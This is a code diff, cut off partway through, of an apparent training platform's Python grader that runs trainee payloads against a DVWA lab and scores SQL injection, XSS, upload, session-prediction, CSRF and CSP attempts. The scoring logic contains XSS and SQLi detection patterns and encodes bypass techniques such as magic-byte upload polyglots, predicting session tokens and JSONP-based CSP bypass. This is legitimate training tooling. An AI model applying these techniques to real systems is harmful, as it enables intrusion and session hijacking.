@@ -1,4 +1,6 @@
+import hashlib
 import html
+import inspect
 import os
 import re
 import threading
@@ -6,7 +8,7 @@ import time
 from contextlib import contextmanager
 from dataclasses import dataclass
 from functools import lru_cache
-from typing import Dict, Iterator, Optional, Tuple
+from typing import Dict, Iterator, List, Optional, Tuple
 from urllib.parse import parse_qs, urljoin, urlparse
 
 import httpx
@@ -20,26 +22,57 @@ MAX_DVWA_RESPONSE_BYTES = 262_144
 
 _GLOBAL_DVWA_MAX = max(1, int(os.getenv("DVWA_MAX_GLOBAL_CONCURRENCY", "8")))
 _USER_DVWA_MAX = max(1, int(os.getenv("DVWA_MAX_USER_CONCURRENCY", "2")))
+_MAX_DVWA_SEM_ENTRIES = 10_000
 _GLOBAL_DVWA_SEM = threading.BoundedSemaphore(_GLOBAL_DVWA_MAX)
 _USER_DVWA_SEMS: Dict[str, threading.BoundedSemaphore] = {}
+_USER_DVWA_LAST_SEEN: Dict[str, float] = {}
 _USER_DVWA_LOCK = threading.Lock()
+_XSS_S_LOCK = threading.Lock()
+
+_HEALTH_CACHE_TTL = 8.0
+_HEALTH_CACHE_LOCK = threading.Lock()
+_HEALTH_FETCH_LOCK = threading.Lock()
+_HEALTH_CACHE: Optional[Tuple[float, Dict[str, object]]] = None
 
 
 @contextmanager
 def acquire_dvwa_slot(user_key: str) -> Iterator[None]:
-    """Acquire per-user and global DVWA execution semaphores with a 2.0s timeout."""
+    """Acquire per-user and global DVWA execution semaphores with bounded user tracking and split 429 messages."""
     key = (user_key or "anonymous").strip() or "anonymous"
+    now = time.time()
     with _USER_DVWA_LOCK:
+        if len(_USER_DVWA_SEMS) >= _MAX_DVWA_SEM_ENTRIES and key not in _USER_DVWA_SEMS:
+            stale_keys = [
+                k for k, ts in _USER_DVWA_LAST_SEEN.items() if now - ts > 1800.0
+            ]
+            for sk in stale_keys:
+                _USER_DVWA_SEMS.pop(sk, None)
+                _USER_DVWA_LAST_SEEN.pop(sk, None)
+            while len(_USER_DVWA_SEMS) >= _MAX_DVWA_SEM_ENTRIES:
+                oldest = min(_USER_DVWA_LAST_SEEN, key=_USER_DVWA_LAST_SEEN.get, default=None)
+                if oldest is None:
+                    break
+                _USER_DVWA_SEMS.pop(oldest, None)
+                _USER_DVWA_LAST_SEEN.pop(oldest, None)
         user_sem = _USER_DVWA_SEMS.get(key)
         if user_sem is None:
             user_sem = threading.BoundedSemaphore(_USER_DVWA_MAX)
             _USER_DVWA_SEMS[key] = user_sem
+        _USER_DVWA_LAST_SEEN[key] = now
 
     if not user_sem.acquire(timeout=2.0):
-        raise HTTPException(status_code=429, detail="Too many concurrent lab executions")
+        raise HTTPException(
+            status_code=429,
+            detail="Another lab run is still finishing on your account — wait a moment and retry.",
+            headers={"Retry-After": "3"},
+        )
     try:
         if not _GLOBAL_DVWA_SEM.acquire(timeout=2.0):
-            raise HTTPException(status_code=429, detail="Too many concurrent lab executions")
+            raise HTTPException(
+                status_code=429,
+                detail="Lab range is busy with other trainees — your run was not scored. Retry in ~3s.",
+                headers={"Retry-After": "3"},
+            )
         try:
             yield
         finally:
@@ -180,6 +213,8 @@ def _build_wire_trace(
         "request_headers": req_headers,
         "request_body_preview": (request_body_preview or "")[:240],
         "response_status": resp.status_code,
+        "status_code": resp.status_code,
+        "body_bytes": len(getattr(resp, "content", b"") or b""),
         "response_headers": resp_headers,
         "set_cookies": [sc[:160] for sc in set_cookies[:5]],
         "body_snippet": body_text,
@@ -324,10 +359,14 @@ def _create_dvwa_session(
         yield client
 
 
-def check_dvwa_health() -> Dict[str, object]:
-    """Probe DVWA reachability and database initialization status."""
-    base_url = _get_base_url()
-    timeout = min(_get_timeout(), 3.0)
+def clear_dvwa_health_cache() -> None:
+    """Clear cached DVWA health response (for tests)."""
+    global _HEALTH_CACHE
+    with _HEALTH_CACHE_LOCK:
+        _HEALTH_CACHE = None
+
+
+def _probe_dvwa_health_live(base_url: str, timeout: float) -> Dict[str, object]:
     try:
         with httpx.Client(base_url=base_url, follow_redirects=False, timeout=timeout) as client:
             resp = _follow_safe_internal_redirect(client, client.get("/login.php", follow_redirects=False))
@@ -369,6 +408,36 @@ def check_dvwa_health() -> Dict[str, object]:
             "initialized": False,
             "base_url": base_url,
         }
+
+
+def check_dvwa_health(force: bool = False) -> Dict[str, object]:
+    """Probe DVWA reachability with a singleflight 8s TTL cache (bypassed only by admin ?force=1)."""
+    global _HEALTH_CACHE
+    now = time.monotonic()
+    if not force:
+        with _HEALTH_CACHE_LOCK:
+            if _HEALTH_CACHE is not None:
+                cached_at, cached_payload = _HEALTH_CACHE
+                age = now - cached_at
+                if age < _HEALTH_CACHE_TTL:
+                    return {**cached_payload, "cached": True, "cache_age_seconds": max(0, int(age))}
+
+    with _HEALTH_FETCH_LOCK:
+        now = time.monotonic()
+        if not force:
+            with _HEALTH_CACHE_LOCK:
+                if _HEALTH_CACHE is not None:
+                    cached_at, cached_payload = _HEALTH_CACHE
+                    age = now - cached_at
+                    if age < _HEALTH_CACHE_TTL:
+                        return {**cached_payload, "cached": True, "cache_age_seconds": max(0, int(age))}
+
+        base_url = _get_base_url()
+        timeout = min(_get_timeout(), 3.0)
+        fresh = _probe_dvwa_health_live(base_url, timeout)
+        with _HEALTH_CACHE_LOCK:
+            _HEALTH_CACHE = (time.monotonic(), fresh)
+        return {**fresh, "cached": False, "cache_age_seconds": 0}
 
 
 @lru_cache(maxsize=64)
@@ -447,19 +516,25 @@ def fetch_all_dvwa_sources(module_key: str) -> Dict[str, str]:
         return {}
 
 
-def _run_sqli(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
+def _run_sqli(
+    client: httpx.Client,
+    payload: str,
+    level: str,
+    overrides: Optional[dict] = None,
+) -> DvwaCheckResult:
     page = client.get("/vulnerabilities/sqli/")
     data = {"id": payload, "Submit": "Submit"}
     token = _extract_user_token(page.text)
     if token:
         data["user_token"] = token
-    if level == "medium":
-        resp = client.post("/vulnerabilities/sqli/", data=data)
-        req_preview = f"id={payload}&Submit=Submit"
-    elif level == "high":
+    explicit_method = ((overrides or {}).get("method") or "").upper()
+    if level == "high":
         client.post("/vulnerabilities/sqli/session-input.php", data=data)
         resp = client.get("/vulnerabilities/sqli/")
         req_preview = f"session-input id={payload}"
+    elif level == "medium" or explicit_method == "POST":
+        resp = client.post("/vulnerabilities/sqli/", data=data)
+        req_preview = f"id={payload}&Submit=Submit"
     else:
         resp = client.get("/vulnerabilities/sqli/", params=data)
         req_preview = ""
@@ -489,6 +564,21 @@ def _run_sqli(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult
     )
 
 
+_UNESCAPED_XSS_RE = re.compile(
+    r"<\s*(?:script|svg|iframe|object|embed|body)\b"
+    r"|<[a-z][a-z0-9]*\b[^>]*\bon[a-z]+\s*="
+    r"|<\s*a\b[^>]*\bhref\s*=\s*['\"]?\s*javascript:",
+    re.IGNORECASE,
+)
+
+
+def _has_unescaped_xss(html_fragment: str) -> bool:
+    """Return True only when raw unescaped executable HTML/JS tags or event handlers exist."""
+    if not html_fragment:
+        return False
+    return bool(_UNESCAPED_XSS_RE.search(html_fragment))
+
+
 def _run_xss_r(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
     page = client.get("/vulnerabilities/xss_r/")
     params = {"name": payload}
@@ -498,11 +588,9 @@ def _run_xss_r(client: httpx.Client, payload: str, level: str) -> DvwaCheckResul
     resp = client.get("/vulnerabilities/xss_r/", params=params)
     hello_match = re.search(r"<pre>\s*Hello\s*(.*?)</pre>", resp.text, re.IGNORECASE | re.DOTALL)
     rendered = hello_match.group(1) if hello_match else ""
-    lowered = rendered.lower()
-    xss_markers = ("<script", "onerror=", "onload=", "onfocus=", "<svg", "javascript:")
-    matched = bool(rendered) and any(marker in lowered for marker in xss_markers)
+    matched = _has_unescaped_xss(rendered)
     evidence = (
-        f"Reflected output: Hello {_clean_html_text(rendered, 180)} (raw markers present={matched})"
+        f"Reflected output: Hello {_clean_html_text(rendered, 180)} (unescaped XSS={matched})"
         if hello_match
         else f"No reflected <pre>Hello ...</pre> sink rendered under '{level}' security."
     )
@@ -516,58 +604,97 @@ def _run_xss_r(client: httpx.Client, payload: str, level: str) -> DvwaCheckResul
     )
 
 
-def _run_xss_s(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
+def _run_xss_s(
+    client: httpx.Client,
+    payload: str,
+    level: str,
+    overrides: Optional[dict] = None,
+) -> DvwaCheckResult:
+    if not _XSS_S_LOCK.acquire(timeout=8.0):
+        raise HTTPException(
+            status_code=429,
+            detail="Stored XSS lab guestbook is busy with another trainee — your run was not scored. Retry in ~3s.",
+            headers={"Retry-After": "3"},
+        )
     try:
-        page = client.get("/vulnerabilities/xss_s/")
-        data = {
-            "txtName": "cf_probe",
-            "mtxMessage": payload,
-            "btnSign": "Sign Guestbook",
-        }
-        token = _extract_user_token(page.text)
-        if token:
-            data["user_token"] = token
-        resp = client.post("/vulnerabilities/xss_s/", data=data)
-        gb_blocks = _GUESTBOOK_RE.findall(resp.text)
-        comments_html = "\n".join(gb_blocks)
-        lowered = comments_html.lower()
-        xss_markers = ("<script", "onerror=", "onload=", "onfocus=", "<svg", "javascript:")
-        matched = bool(comments_html) and any(marker in lowered for marker in xss_markers)
-        evidence = (
-            f"Guestbook sink rendered: {_clean_html_text(comments_html, 220)}"
-            if comments_html
-            else f"Guestbook submission did not persist raw markup under '{level}' security."
-        )
-        return DvwaCheckResult(
-            matched,
-            "dvwa_live",
-            resp.status_code,
-            level,
-            evidence,
-            wire_trace=_build_wire_trace(resp, request_body_preview=f"txtName=cf_probe&mtxMessage={payload}"),
-        )
-    finally:
         try:
-            clear_page = client.get("/vulnerabilities/xss_s/")
-            clear_data = {"btnClear": "Clear Guestbook"}
-            clear_token = _extract_user_token(clear_page.text)
-            if clear_token:
-                clear_data["user_token"] = clear_token
-            client.post("/vulnerabilities/xss_s/", data=clear_data)
-        except Exception:
-            pass
+            # Clear stale rows before inserting this nonce-scoped entry so concurrent trainees never cross-read
+            pre_page = client.get("/vulnerabilities/xss_s/")
+            pre_token = _extract_user_token(pre_page.text)
+            pre_clear = {"btnClear": "Clear Guestbook"}
+            if pre_token:
+                pre_clear["user_token"] = pre_token
+            client.post("/vulnerabilities/xss_s/", data=pre_clear)
+
+            page = client.get("/vulnerabilities/xss_s/")
+            stripped = payload.strip()
+            txt_name = stripped
+            mtx_message = stripped
+            if "txtName=" in stripped or "mtxMessage=" in stripped:
+                qs = parse_qs(stripped.lstrip("?"))
+                txt_name = (qs.get("txtName") or [stripped])[0]
+                mtx_message = (qs.get("mtxMessage") or [stripped])[0]
+            data = {
+                "txtName": txt_name[:96] or f"cf_{int(time.time() * 1000) % 100000}",
+                "mtxMessage": mtx_message,
+                "btnSign": "Sign Guestbook",
+            }
+            token = _extract_user_token(page.text)
+            if token:
+                data["user_token"] = token
+            resp = client.post("/vulnerabilities/xss_s/", data=data)
+            gb_blocks = _GUESTBOOK_RE.findall(resp.text)
+            comments_html = "\n".join(gb_blocks)
+            matched = _has_unescaped_xss(comments_html)
+            evidence = (
+                f"Guestbook sink rendered (unescaped XSS={matched}): {_clean_html_text(comments_html, 200)}"
+                if comments_html
+                else f"Guestbook submission did not persist raw markup under '{level}' security."
+            )
+            return DvwaCheckResult(
+                matched,
+                "dvwa_live",
+                resp.status_code,
+                level,
+                evidence,
+                wire_trace=_build_wire_trace(resp, request_body_preview=f"txtName={data['txtName']}&mtxMessage={data['mtxMessage'][:120]}"),
+            )
+        finally:
+            try:
+                clear_page = client.get("/vulnerabilities/xss_s/")
+                clear_data = {"btnClear": "Clear Guestbook"}
+                clear_token = _extract_user_token(clear_page.text)
+                if clear_token:
+                    clear_data["user_token"] = clear_token
+                client.post("/vulnerabilities/xss_s/", data=clear_data)
+            except Exception:
+                pass
+    finally:
+        _XSS_S_LOCK.release()
 
 
-def _run_xss_d(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
+def _run_xss_d(
+    client: httpx.Client,
+    payload: str,
+    level: str,
+    overrides: Optional[dict] = None,
+) -> DvwaCheckResult:
+    raw = payload.strip()
+    query_val = raw
+    fragment_val = ""
+    if "#" in raw:
+        query_val, fragment_val = raw.split("#", 1)
+    send_params = {"default": query_val} if query_val else {"default": "English"}
     resp = client.get(
         "/vulnerabilities/xss_d/",
-        params={"default": payload},
+        params=send_params,
         follow_redirects=False,
     )
-    lowered = payload.lower()
+    active_vector = fragment_val if fragment_val else query_val
+    lowered_vec = active_vector.lower()
     dangerous = any(
-        marker in lowered
-        for marker in ("<script", "javascript:", "onerror", "onload", "onfocus", "<svg", "<img")
+        marker in lowered_vec
+        for marker in ("<script", "javascript:", "onerror=", "onload=", "onfocus=", "<svg", "<img")
     )
     decodes_uri = "decodeuri(lang)" in resp.text.lower()
     not_redirected = resp.status_code == 200
@@ -651,26 +778,34 @@ def _run_exec(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult
     )
 
 
-def _run_sqli_blind(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
+def _run_sqli_blind(
+    client: httpx.Client,
+    payload: str,
+    level: str,
+    overrides: Optional[dict] = None,
+) -> DvwaCheckResult:
+    ov_cookies = (overrides or {}).get("cookies") or {}
+    cookie_id = ov_cookies.get("id")
+    effective_id = cookie_id if cookie_id is not None else payload
     page = client.get("/vulnerabilities/sqli_blind/")
-    data = {"id": payload, "Submit": "Submit"}
+    data = {"id": effective_id, "Submit": "Submit"}
     token = _extract_user_token(page.text)
     if token:
         data["user_token"] = token
     if level == "medium":
         resp = client.post("/vulnerabilities/sqli_blind/", data=data)
-        req_preview = f"id={payload}&Submit=Submit"
+        req_preview = f"id={effective_id}&Submit=Submit"
     elif level == "high":
-        _validate_no_crlf(payload, "cookie:id")
+        _validate_no_crlf(effective_id, "cookie:id")
         host = urlparse(_get_base_url()).hostname or ""
-        client.cookies.set("id", payload, domain=host, path="/")
+        client.cookies.set("id", effective_id, domain=host, path="/")
         resp = client.get("/vulnerabilities/sqli_blind/")
-        req_preview = f"Cookie: id={payload}"
+        req_preview = f"Cookie: id={effective_id}"
     else:
         resp = client.get("/vulnerabilities/sqli_blind/", params=data)
         req_preview = ""
     exists = "User ID exists in the database." in resp.text
-    lowered = payload.lower()
+    lowered = effective_id.lower()
     has_sqli_syntax = any(
         tok in lowered for tok in ("'", '"', " union ", " or ", " and ", "--", "#", "sleep(", "benchmark(")
     )
@@ -691,48 +826,112 @@ def _run_sqli_blind(client: httpx.Client, payload: str, level: str) -> DvwaCheck
     )
 
 
-def _extract_upload_filename_and_mime(payload: str) -> Tuple[Optional[str], str]:
+_SAFE_UPLOAD_FILENAME_RE = re.compile(r"^[A-Za-z0-9][A-Za-z0-9_.\-]{0,63}$")
+_FILE_HEADER_TEMPLATES = {
+    "none": b"CYBERFORGE_UPLOAD_PROBE_OK",
+    "gif89a": b"GIF89a;CYBERFORGE_UPLOAD_PROBE_OK",
+    "png": b"\x89PNG\r\n\x1a\nCYBERFORGE_UPLOAD_PROBE_OK",
+    "jpeg": b"\xff\xd8\xff\xe0CYBERFORGE_UPLOAD_PROBE_OK",
+}
+
+
+def _sanitize_upload_basename(raw_name: str) -> Optional[str]:
+    cleaned = (raw_name or "").strip()
+    if not cleaned or "/" in cleaned or "\\" in cleaned or ".." in cleaned:
+        return None
+    base = os.path.basename(cleaned)
+    if not _SAFE_UPLOAD_FILENAME_RE.fullmatch(base):
+        return None
+    return base
+
+
+def _extract_upload_filename_and_mime(
+    payload: str,
+    overrides: Optional[dict] = None,
+) -> Tuple[Optional[str], str, bytes]:
+    ov = overrides or {}
     lowered = payload.lower()
-    mime = "image/jpeg" if ("image/jpeg" in lowered or "mime" in lowered or "polyglot" in lowered or ".jpg" in lowered or "gif89" in lowered) else "application/octet-stream"
-    if "image/png" in lowered or ".png" in lowered:
+    raw_mime = (ov.get("mime_type") or (ov.get("headers") or {}).get("Content-Type") or "").strip()
+    if raw_mime:
+        _validate_no_crlf(raw_mime, "mime_type")
+        mime = raw_mime[:80]
+    elif "image/png" in lowered:
         mime = "image/png"
-    match = re.search(r"([A-Za-z0-9_.\-]+\.(?:php[0-9]?|phtml|phar|sh|html|txt|jpg|jpeg|png|gif|exe))", payload, re.IGNORECASE)
-    if match:
-        return match.group(1), mime
-    if any(tok in lowered for tok in (".php", "webshell", "shell")):
-        return "cf_probe.php", mime
-    return None, mime
+    elif "image/jpeg" in lowered or "image/jpg" in lowered:
+        mime = "image/jpeg"
+    elif "image/gif" in lowered:
+        mime = "image/gif"
+    else:
+        mime = "application/octet-stream"
+
+    raw_fname = (ov.get("filename") or "").strip()
+    if raw_fname:
+        _validate_no_crlf(raw_fname, "filename")
+        filename = _sanitize_upload_basename(raw_fname)
+    else:
+        match = re.search(
+            r"([A-Za-z0-9_.\-]+\.(?:php[0-9]?|phtml|phar|sh|html|txt|jpg|jpeg|png|gif|exe))",
+            payload,
+            re.IGNORECASE,
+        )
+        if match:
+            filename = _sanitize_upload_basename(match.group(1))
+        elif any(tok in lowered for tok in (".php", "webshell", "shell")):
+            filename = "cf_probe.php"
+        else:
+            filename = None
+
+    raw_hdr = (ov.get("file_header") or "").strip().lower()
+    if raw_hdr in _FILE_HEADER_TEMPLATES:
+        file_bytes = _FILE_HEADER_TEMPLATES[raw_hdr]
+    elif "gif89" in lowered:
+        file_bytes = _FILE_HEADER_TEMPLATES["gif89a"]
+    elif "\x89png" in lowered or "png_magic" in lowered:
+        file_bytes = _FILE_HEADER_TEMPLATES["png"]
+    else:
+        file_bytes = _FILE_HEADER_TEMPLATES["none"]
+
+    return filename, mime, file_bytes
 
 
-def _run_upload(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
-    filename, mime_type = _extract_upload_filename_and_mime(payload)
+def _bound_upload_storage_name(filename: str) -> str:
+    """Normalize uploaded filename to a fixed overwrite basename per extension to prevent disk exhaustion."""
+    lower = filename.lower()
+    suffix_match = re.search(r"((?:\.php[0-9]?|\.phtml|\.phar)?\.[a-z0-9]{1,8})$", lower)
+    suffix = suffix_match.group(1) if suffix_match else ".txt"
+    return f"cf_probe{suffix}"
+
+
+def _run_upload(
+    client: httpx.Client,
+    payload: str,
+    level: str,
+    overrides: Optional[dict] = None,
+) -> DvwaCheckResult:
+    filename, mime_type, file_bytes = _extract_upload_filename_and_mime(payload, overrides=overrides)
     if not filename:
         return DvwaCheckResult(
             False,
             "dvwa_live",
             200,
             level,
-            "Payload did not specify an executable or bypass upload filename (e.g. cf_probe.php).",
+            "Specify an upload filename inside the Upload workbench (or payload) to probe move_uploaded_file().",
         )
     ext = filename.rsplit(".", 1)[-1].lower() if "." in filename else ""
     is_risky_target = ext in {"php", "php5", "phtml", "phar", "sh", "html", "exe"} or ".php." in filename.lower()
+    storage_name = _bound_upload_storage_name(filename)
     page = client.get("/vulnerabilities/upload/")
     data = {"Upload": "Upload", "MAX_FILE_SIZE": "100000"}
     token = _extract_user_token(page.text)
     if token:
         data["user_token"] = token
-    file_bytes = (
-        b"GIF89a;CYBERFORGE_UPLOAD_PROBE_OK"
-        if ("gif89" in payload.lower() or mime_type in {"image/jpeg", "image/png"} or ".php." in filename.lower())
-        else b"CYBERFORGE_UPLOAD_PROBE_OK"
-    )
-    files = {"uploaded": (filename, file_bytes, mime_type)}
+    files = {"uploaded": (storage_name, file_bytes, mime_type)}
     resp = client.post("/vulnerabilities/upload/", data=data, files=files)
     uploaded_ok = "succesfully uploaded!" in resp.text.lower() or "successfully uploaded!" in resp.text.lower()
     matched = uploaded_ok and is_risky_target
     evidence = _extract_pre_evidence(
         resp.text,
-        fallback=f"Upload attempt for '{filename}' ({mime_type}) returned HTTP {resp.status_code}.",
+        fallback=f"Upload attempt for '{storage_name}' ({mime_type}) returned HTTP {resp.status_code}.",
     )
     return DvwaCheckResult(
         matched,
@@ -740,7 +939,7 @@ def _run_upload(client: httpx.Client, payload: str, level: str) -> DvwaCheckResu
         resp.status_code,
         level,
         evidence,
-        wire_trace=_build_wire_trace(resp, request_body_preview=f"multipart filename={filename}; Content-Type={mime_type}"),
+        wire_trace=_build_wire_trace(resp, request_body_preview=f"multipart filename={storage_name}; Content-Type={mime_type}"),
     )
 
 
@@ -752,11 +951,14 @@ def _extract_dvwa_session_cookie(resp: httpx.Response) -> Optional[str]:
     return resp.cookies.get("dvwaSession")
 
 
-def _run_weak_id(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
-    lowered = payload.lower()
-    probes_session = any(
-        tok in lowered for tok in ("dvwasession", "session", "cookie", "weak_id", "sequential", "predict")
-    )
+def _run_weak_id(
+    client: httpx.Client,
+    payload: str,
+    level: str,
+    overrides: Optional[dict] = None,
+    internal_defense_check: bool = False,
+) -> DvwaCheckResult:
+    probe_only = bool((overrides or {}).get("probe_only"))
     page = client.get("/vulnerabilities/weak_id/")
     data = {}
     token = _extract_user_token(page.text)
@@ -764,16 +966,59 @@ def _run_weak_id(client: httpx.Client, payload: str, level: str) -> DvwaCheckRes
         data["user_token"] = token
     r1 = client.post("/vulnerabilities/weak_id/", data=data)
     r2 = client.post("/vulnerabilities/weak_id/", data=data)
-    v1 = _extract_dvwa_session_cookie(r1) or ""
-    v2 = _extract_dvwa_session_cookie(r2) or ""
-    weak_token = bool(v1 and v2) and (len(v1) < 20 or (v1.isdigit() and v2.isdigit()))
-    matched = probes_session and weak_token
-    if not probes_session:
-        evidence = f"Payload did not probe session cookie generation (observed dvwaSession samples: '{v1}', '{v2}')."
-    elif weak_token:
-        evidence = f"Predictable sequential/short dvwaSession cookies issued: '{v1}' -> '{v2}' (len={len(v1)})."
+    v1 = (_extract_dvwa_session_cookie(r1) or "").strip()
+    v2 = (_extract_dvwa_session_cookie(r2) or "").strip()
+
+    is_sequential = v1.isdigit() and v2.isdigit() and (int(v2) == int(v1) + 1 or (int(v1) < 1000 and int(v2) < 1000))
+    now_epoch = int(time.time())
+    is_timestamp = v1.isdigit() and v2.isdigit() and abs(int(v2) - now_epoch) <= 120
+    md5_lookup = {hashlib.md5(str(i).encode("utf-8")).hexdigest(): i for i in range(1, 25)}
+    is_md5_counter = v1.lower() in md5_lookup and v2.lower() in md5_lookup
+    server_predictable = is_sequential or is_timestamp or is_md5_counter
+
+    stripped = payload.strip()
+    if probe_only:
+        evidence = f"Sampled consecutive dvwaSession tokens: '{v1}' -> '{v2}' (len={len(v1)})."
+        return DvwaCheckResult(
+            False,
+            "dvwa_live",
+            r2.status_code,
+            level,
+            evidence,
+            wire_trace=_build_wire_trace(r2, request_body_preview="POST /vulnerabilities/weak_id/ (sample x2)"),
+        )
+
+    if internal_defense_check:
+        matched = server_predictable
+    else:
+        candidate = stripped
+        if "=" in candidate:
+            candidate = candidate.split("=", 1)[1].strip()
+        if ":" in candidate:
+            candidate = candidate.split(":", 1)[1].strip()
+        candidate = candidate.strip("; ")
+
+        matched = False
+        if level == "low" and is_sequential and candidate.isdigit():
+            matched = int(candidate) in {int(v1) + 1, int(v2) + 1}
+        elif level == "medium" and is_timestamp and candidate.isdigit():
+            matched = abs(int(candidate) - int(v2)) <= 20
+        elif level == "high" and is_md5_counter:
+            idx2 = md5_lookup[v2.lower()]
+            idx1 = md5_lookup[v1.lower()]
+            expected_hashes = {
+                hashlib.md5(str(idx1 + 1).encode("utf-8")).hexdigest(),
+                hashlib.md5(str(idx2 + 1).encode("utf-8")).hexdigest(),
+            }
+            matched = candidate.lower() in expected_hashes
+
+    if matched:
+        evidence = f"Predicted next dvwaSession token verified against generator samples '{v1}' -> '{v2}'."
+    elif server_predictable:
+        evidence = f"Server issued predictable samples '{v1}' -> '{v2}', but submitted prediction did not match next token formula."
     else:
         evidence = f"High-entropy dvwaSession cookies issued under '{level}': '{v1[:16]}...' (len={len(v1)})."
+
     return DvwaCheckResult(
         matched,
         "dvwa_live",
@@ -784,41 +1029,56 @@ def _run_weak_id(client: httpx.Client, payload: str, level: str) -> DvwaCheckRes
     )
 
 
-def _run_csrf(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
-    lowered = payload.lower()
-    is_csrf_vector = any(
-        tok in lowered
-        for tok in ("password_new", "password_conf", "change=", "csrf", "<form", "<img", "vulnerabilities/csrf", "fetch(")
-    )
-    if not is_csrf_vector:
+def _run_csrf(
+    client: httpx.Client,
+    payload: str,
+    level: str,
+    overrides: Optional[dict] = None,
+) -> DvwaCheckResult:
+    ov_headers = (overrides or {}).get("headers") or {}
+    parsed_qs = parse_qs(payload.lstrip("?")) if ("=" in payload) else {}
+    p_new = (parsed_qs.get("password_new") or [""])[0]
+    p_conf = (parsed_qs.get("password_conf") or [""])[0]
+    if not p_new or not p_conf:
         return DvwaCheckResult(
             False,
             "dvwa_live",
             200,
             level,
-            "Payload does not forge a password_new/password_conf CSRF state-change request.",
+            "Supply explicit password_new and password_conf query parameters in your forged request.",
+        )
+    if p_new != p_conf:
+        return DvwaCheckResult(
+            False,
+            "dvwa_live",
+            200,
+            level,
+            "Password confirmation mismatch — password_new and password_conf must match to trigger state change.",
         )
 
-    pwd = _get_password()
+    # Transmit DVWA's configured credential so live CSRF/Referer/anti-CSRF checks execute
+    # accurately without ever mutating DVWA's shared admin login password.
+    invariant_pw = _get_password()
     params = {
-        "password_new": pwd,
-        "password_conf": pwd,
-        "Change": "Change",
+        "password_new": invariant_pw,
+        "password_conf": invariant_pw,
+        "Change": (parsed_qs.get("Change") or ["Change"])[0],
     }
-    if "password_conf=" in lowered and "password_new=" in lowered:
-        parsed_qs = parse_qs(payload.lstrip("?"))
-        if parsed_qs.get("password_new") and parsed_qs.get("password_conf"):
-            if parsed_qs["password_new"][0] != parsed_qs["password_conf"][0]:
-                params["password_conf"] = parsed_qs["password_conf"][0] + "_mismatch"
 
     headers = {}
-    if "referer:" in lowered or "referer=" in lowered or "127.0.0.1" in lowered or "localhost" in lowered:
-        headers["Referer"] = f"{_get_base_url()}/vulnerabilities/csrf/"
+    explicit_referer = (ov_headers.get("Referer") or ov_headers.get("referer") or "").strip()
+    if not explicit_referer:
+        ref_match = re.search(r"(?:^|[;\n&])referer\s*[:=]\s*([^\s;&]+)", payload, re.IGNORECASE)
+        if ref_match:
+            explicit_referer = ref_match.group(1).strip()
+    if explicit_referer:
+        _validate_no_crlf(explicit_referer, "header:Referer")
+        headers["Referer"] = explicit_referer[:256]
 
     resp = client.get("/vulnerabilities/csrf/", params=params, headers=headers, follow_redirects=False)
     matched = resp.status_code == 200 and "Password Changed." in resp.text
     if resp.status_code in (301, 302, 303, 307, 308):
-        evidence = f"CSRF request rejected with HTTP {resp.status_code} redirect (missing anti-CSRF token)."
+        evidence = f"CSRF request rejected with HTTP {resp.status_code} redirect (missing anti-CSRF user_token)."
     else:
         evidence = _extract_pre_evidence(
             resp.text,
@@ -882,7 +1142,12 @@ def _run_brute(client: httpx.Client, payload: str, level: str) -> DvwaCheckResul
     )
 
 
-def _run_csp(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
+def _run_csp(
+    client: httpx.Client,
+    payload: str,
+    level: str,
+    overrides: Optional[dict] = None,
+) -> DvwaCheckResult:
     page = client.get("/vulnerabilities/csp/")
     data = {"include": payload.strip()}
     token = _extract_user_token(page.text)
@@ -893,6 +1158,15 @@ def _run_csp(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
     lowered_csp = csp_header.lower()
     stripped = payload.strip()
     lowered_payload = stripped.lower()
+    if ".." in stripped or "\\" in stripped:
+        return DvwaCheckResult(
+            False,
+            "dvwa_live",
+            resp.status_code,
+            level,
+            "Blocked invalid path traversal sequence inside CSP include input.",
+            wire_trace=_build_wire_trace(resp, request_body_preview=f"include={stripped}"),
+        )
 
     matched = False
     if lowered_payload.startswith(("http://", "https://")):
@@ -900,6 +1174,20 @@ def _run_csp(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
         host_allowed = bool(host) and (host in lowered_csp)
         script_tag_injected = f"<script src='{stripped}'" in resp.text or f'<script src="{stripped}"' in resp.text
         matched = host_allowed and script_tag_injected
+    elif "jsonp.php" in lowered_payload and "callback=" in lowered_payload:
+        parsed_inc = urlparse(stripped)
+        rel_path = parsed_inc.path.lstrip("/")
+        cb_name = parse_qs(parsed_inc.query).get("callback", [""])[0].strip()
+        if (
+            level != "impossible"
+            and "source/high.js" in resp.text
+            and rel_path in {"source/jsonp.php", "vulnerabilities/csp/source/jsonp.php"}
+            and re.fullmatch(r"[A-Za-z0-9_.$]{1,64}", cb_name)
+            and "'self'" in lowered_csp
+            and "'nonce-" not in lowered_csp
+        ):
+            cb_resp = client.get("/vulnerabilities/csp/source/jsonp.php", params={"callback": cb_name})
+            matched = cb_resp.status_code == 200 and f"{cb_name}(" in cb_resp.text
     elif "<script" in lowered_payload:
         nonce_match = re.search(r"nonce=['\"]([^'\"]+)['\"]", stripped, re.IGNORECASE)
         if nonce_match and f"'nonce-{nonce_match.group(1).lower()}'" in lowered_csp:
@@ -921,7 +1209,13 @@ def _run_csp(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
     )
 
 
-def _run_captcha(client: httpx.Client, payload: str, level: str) -> DvwaCheckResult:
+def _run_captcha(
+    client: httpx.Client,
+    payload: str,
+    level: str,
+    overrides: Optional[dict] = None,
+) -> DvwaCheckResult:
+    ov_headers = (overrides or {}).get("headers") or {}
     lowered = payload.lower()
     is_probe = any(
         tok in lowered
@@ -961,30 +1255,34 @@ def _run_captcha(client: httpx.Client, payload: str, level: str) -> DvwaCheckRes
         data["g-recaptcha-response"] = ""
 
     headers = {}
-    if "user-agent" in lowered or "recaptcha" in lowered:
-        if qs.get("User-Agent"):
-            headers["User-Agent"] = _validate_no_crlf(qs["User-Agent"][0], "header:User-Agent")
-        elif qs.get("user-agent"):
